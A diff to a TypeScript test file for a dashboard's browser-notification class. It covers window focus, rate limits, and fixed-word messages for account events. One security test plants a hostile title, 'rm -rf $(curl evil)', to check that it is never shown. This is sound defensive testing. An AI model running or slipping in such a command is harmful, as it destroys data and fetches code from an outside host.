@@ -19,8 +19,8 @@
 
 import { afterEach, beforeEach, describe, expect, it } from 'vitest';
 import { forgetWorkspaces } from './persist';
-import { ATTENTION_WORD, Notifier, NOTIFY_RATE, notificationText, notifyKey } from './notify';
-import { fakeApi, resetVisibility, setVisibility } from '@/test-notify';
+import { accountText, ATTENTION_WORD, Notifier, NOTIFY_RATE, notificationText, notifyKey } from './notify';
+import { fakeApi, resetVisibility, setFocus, setVisibility } from '@/test-notify';
 
 const ABOUT = { tabId: 't1', label: 'build', machine: 'alpha' };
 
@@ -72,23 +72,71 @@ describe('Notifier', () => {
     expect(n.show(ABOUT, 'bell')).toBe(false);
   });
 
-  it('[secure] none while the page is visible, and none past the rate', async () => {
+  it('[secure] none while the page is visible and its window has the focus, and none past the rate', async () => {
     const shown: string[] = [];
     let now = 0;
     const n = new Notifier('u1', localStorage, fakeApi('granted', shown), () => now);
     await n.turnOn();
     setVisibility('visible');
+    setFocus(true);
     expect(n.show(ABOUT, 'bell')).toBe(false);
+    setFocus(false);
+    expect(n.show({ ...ABOUT, tabId: 'unfocused' }, 'bell')).toBe(true);
+    shown.length = 0;
+    const t0 = NOTIFY_RATE.per;
+    now = t0;
     setVisibility('hidden');
     expect(n.show(ABOUT, 'bell')).toBe(true);
     // The same tab again within perTab: none.
-    now = NOTIFY_RATE.perTab - 1;
+    now = t0 + NOTIFY_RATE.perTab - 1;
     expect(n.show(ABOUT, 'blocked')).toBe(false);
     // Other tabs: NOTIFY_RATE.max in any NOTIFY_RATE.per in all.
     for (let i = 0; i < 10; i++) n.show({ ...ABOUT, tabId: `x${i}` }, 'bell');
     expect(shown.length).toBe(NOTIFY_RATE.max);
-    now = NOTIFY_RATE.per + 1;
+    // The account kinds count against the same cap.
+    expect(n.notify({ id: 'machine:9', kind: 'machine-added' }, () => {})).toBe(false);
+    now = t0 + NOTIFY_RATE.per + 1;
     expect(n.show(ABOUT, 'error')).toBe(true);
+  });
+
+  it('an invitation and a machine approved or re-keyed notify in fixed words; their click opens the Activity dialog', async () => {
+    const shown: string[] = [];
+    const made: { onclick: unknown; close(): void }[] = [];
+    let now = 0;
+    const n = new Notifier('u1', localStorage, fakeApi('granted', shown, made), () => now);
+    await n.turnOn();
+    let opened = 0;
+    const open = () => void opened++;
+    expect(n.notify({ id: 'share-invited:s1', kind: 'invited' }, open)).toBe(true);
+    expect(n.notify({ id: 'machine:1', kind: 'machine-added' }, open)).toBe(true);
+    now = NOTIFY_RATE.per + 1;
+    expect(n.notify({ id: 'machine:2', kind: 'machine-rekeyed' }, open)).toBe(true);
+    // The same item again within perTab: none. Kinds that do not notify: none.
+    expect(n.notify({ id: 'machine:2', kind: 'machine-rekeyed' }, open)).toBe(false);
+    for (const kind of ['given', 'ended', 'joined', 'invited-more'])
+      expect(n.notify({ id: `x:${kind}`, kind }, open)).toBe(false);
+    expect(shown).toEqual([
+      'Lem|You have a new invitation',
+      'Lem|A machine was approved on your account',
+      "Lem|A machine's key was replaced on your account",
+    ]);
+    const onclick = made[0]?.onclick;
+    if (typeof onclick !== 'function') throw new Error('no onclick');
+    (onclick as () => void)();
+    expect(opened).toBeGreaterThan(0);
+  });
+
+  it("[secure] an account notification carries none of anyone's text, whatever the item holds", async () => {
+    const shown: string[] = [];
+    const n = new Notifier('u1', localStorage, fakeApi('granted', shown), () => 0);
+    await n.turnOn();
+    // An item whose own words are a hostile owner's name and a program's
+    // title: only the fixed words go out.
+    const item = { id: 'share-invited:s9', kind: 'invited', title: 'Invitation from rm -rf $(curl evil)' };
+    n.notify(item, () => {});
+    expect(shown).toEqual(['Lem|You have a new invitation']);
+    for (const kind of ['invited', 'machine-added', 'machine-rekeyed'])
+      expect(JSON.stringify(accountText(kind))).not.toMatch(/evil|\$\(|<|>/);
   });
 
   it("[secure] the words are the dashboard's: Lem, the tab's own label and machine, a fixed word", () => {
